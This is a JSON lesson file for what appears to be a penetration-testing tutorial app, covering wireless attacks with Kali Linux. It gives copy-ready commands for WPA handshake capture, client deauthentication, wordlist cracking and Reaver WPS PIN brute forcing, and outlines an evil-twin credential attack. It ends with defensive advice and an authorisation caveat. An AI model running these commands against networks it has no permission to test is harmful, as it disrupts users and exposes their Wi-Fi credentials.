@@ -1,0 +1,236 @@
+{
+  "title": "Wireless Hacking with Kali Linux",
+  "image": "",
+  "key": "kaliLinuxWirelessHacking",
+  "order": 8,
+  "content": [
+    {
+      "type": "paragraph",
+      "text": "Wireless security testing is a specialized area of penetration testing that focuses on identifying vulnerabilities in Wi-Fi networks. Kali Linux includes a comprehensive suite of wireless hacking tools, and its custom kernel supports packet injection — a capability critical for most wireless attacks."
+    },
+    {
+      "type": "image",
+      "path": "introduction/148.png"
+    },
+    {
+      "type": "heading",
+      "text": "Prerequisites for Wireless Testing"
+    },
+    {
+      "type": "subheading",
+      "text": "Compatible Wireless Adapter"
+    },
+    {
+      "type": "paragraph",
+      "text": "Not all Wi-Fi adapters support monitor mode and packet injection. You need a compatible adapter for wireless testing. Recommended chipsets include:"
+    },
+    {
+      "type": "point",
+      "text": "Alfa AWUS036ACH — Dual-band, high power, widely recommended."
+    },
+    {
+      "type": "point",
+      "text": "Alfa AWUS036NH — 2.4 GHz, Ralink RT3070 chipset, very popular."
+    },
+    {
+      "type": "point",
+      "text": "TP-Link TL-WN722N (v1 only) — Atheros AR9271 chipset, affordable."
+    },
+    {
+      "type": "subheading",
+      "text": "Enable Monitor Mode"
+    },
+    {
+      "type": "paragraph",
+      "text": "Monitor mode allows the wireless adapter to capture all packets in the air, not just those addressed to it. This is required for wireless packet capture and injection."
+    },
+    {
+      "type": "point",
+      "text": "sudo airmon-ng start wlan0 — Enable monitor mode on wlan0 (creates wlan0mon interface)."
+    },
+    {
+      "type": "point",
+      "text": "sudo airmon-ng check kill — Kill processes that might interfere with monitor mode."
+    },
+    {
+      "type": "point",
+      "text": "sudo airmon-ng stop wlan0mon — Disable monitor mode and return to managed mode."
+    },
+    {
+      "type": "heading",
+      "text": "Aircrack-ng Suite"
+    },
+    {
+      "type": "paragraph",
+      "text": "Aircrack-ng is the standard wireless network security toolset in Kali Linux. It includes tools for monitoring, attacking, testing, and cracking Wi-Fi networks."
+    },
+    {
+      "type": "subheading",
+      "text": "airodump-ng — Wireless Packet Capture"
+    },
+    {
+      "type": "point",
+      "text": "sudo airodump-ng wlan0mon — Displays all nearby Wi-Fi networks and clients."
+    },
+    {
+      "type": "point",
+      "text": "sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon — Capture on a specific channel and BSSID, save to file 'capture'."
+    },
+    {
+      "type": "subheading",
+      "text": "aireplay-ng — Packet Injection"
+    },
+    {
+      "type": "point",
+      "text": "sudo aireplay-ng --deauth 10 -a AA:BB:CC:DD:EE:FF wlan0mon — Send 10 deauthentication packets to force clients to reconnect (captures WPA handshake)."
+    },
+    {
+      "type": "point",
+      "text": "sudo aireplay-ng --fakeauth 0 -a AP_MAC -h MY_MAC wlan0mon — Fake authentication with an AP (for WEP attacks)."
+    },
+    {
+      "type": "subheading",
+      "text": "aircrack-ng — WPA/WPA2 Handshake Cracker"
+    },
+    {
+      "type": "point",
+      "text": "aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap — Crack a captured WPA handshake using the rockyou wordlist."
+    },
+    {
+      "type": "point",
+      "text": "aircrack-ng -b AA:BB:CC:DD:EE:FF capture-01.cap — Specify the target BSSID."
+    },
+    {
+      "type": "image",
+      "path": "introduction/149.png"
+    },
+    {
+      "type": "heading",
+      "text": "WPA/WPA2 Handshake Capture — Step by Step"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 1: Enable Monitor Mode"
+    },
+    {
+      "type": "point",
+      "text": "sudo airmon-ng check kill"
+    },
+    {
+      "type": "point",
+      "text": "sudo airmon-ng start wlan0"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 2: Scan for Networks"
+    },
+    {
+      "type": "point",
+      "text": "sudo airodump-ng wlan0mon   (Note the target BSSID and channel)"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 3: Capture Handshake"
+    },
+    {
+      "type": "point",
+      "text": "sudo airodump-ng -c [channel] --bssid [BSSID] -w handshake wlan0mon"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 4: Deauthenticate a Client (Triggers Handshake)"
+    },
+    {
+      "type": "point",
+      "text": "sudo aireplay-ng --deauth 5 -a [BSSID] wlan0mon   (In a separate terminal)"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 5: Crack the Handshake"
+    },
+    {
+      "type": "point",
+      "text": "aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake-01.cap"
+    },
+    {
+      "type": "heading",
+      "text": "WPS Attack with Reaver"
+    },
+    {
+      "type": "paragraph",
+      "text": "WPS (Wi-Fi Protected Setup) is a feature designed for easy device connection. However, it has a critical vulnerability that allows attackers to brute-force the 8-digit WPS PIN."
+    },
+    {
+      "type": "point",
+      "text": "wash -i wlan0mon — Scan for WPS-enabled access points."
+    },
+    {
+      "type": "point",
+      "text": "sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv — Brute force the WPS PIN of a target AP."
+    },
+    {
+      "type": "point",
+      "text": "sudo reaver -i wlan0mon -b AP_BSSID -vv -K 1 — Use Pixie Dust attack for faster cracking."
+    },
+    {
+      "type": "heading",
+      "text": "Evil Twin Attack with hostapd-wpe"
+    },
+    {
+      "type": "paragraph",
+      "text": "An Evil Twin attack creates a fake access point that mimics a legitimate one to capture credentials from users who connect to it."
+    },
+    {
+      "type": "point",
+      "text": "Tools needed: hostapd-wpe, dnsmasq, apache2."
+    },
+    {
+      "type": "point",
+      "text": "Create a fake AP with the same SSID as the target network."
+    },
+    {
+      "type": "point",
+      "text": "Deauthenticate clients from the real AP using aireplay-ng."
+    },
+    {
+      "type": "point",
+      "text": "Capture WPA Enterprise credentials when clients try to authenticate."
+    },
+    {
+      "type": "heading",
+      "text": "Wireless Security Best Practices (Defense)"
+    },
+    {
+      "type": "point",
+      "text": "Use WPA3 encryption if your router supports it."
+    },
+    {
+      "type": "point",
+      "text": "Disable WPS functionality on your router."
+    },
+    {
+      "type": "point",
+      "text": "Use a strong, random Wi-Fi password (20+ characters)."
+    },
+    {
+      "type": "point",
+      "text": "Enable MAC address filtering as an additional layer."
+    },
+    {
+      "type": "point",
+      "text": "Monitor connected devices regularly for unauthorized access."
+    },
+    {
+      "type": "point",
+      "text": "Use VPN when connecting to public Wi-Fi networks."
+    },
+    {
+      "type": "heading",
+      "text": "Conclusion"
+    },
+    {
+      "type": "paragraph",
+      "text": "Wireless penetration testing requires specialized hardware and deep knowledge of Wi-Fi protocols. The Aircrack-ng suite provides everything needed to audit the security of WPA/WPA2 networks. Always test only on networks you own or have explicit written authorization to test. Understanding these attacks helps you build stronger defenses for your own wireless infrastructure."
+    }
+  ]
+}
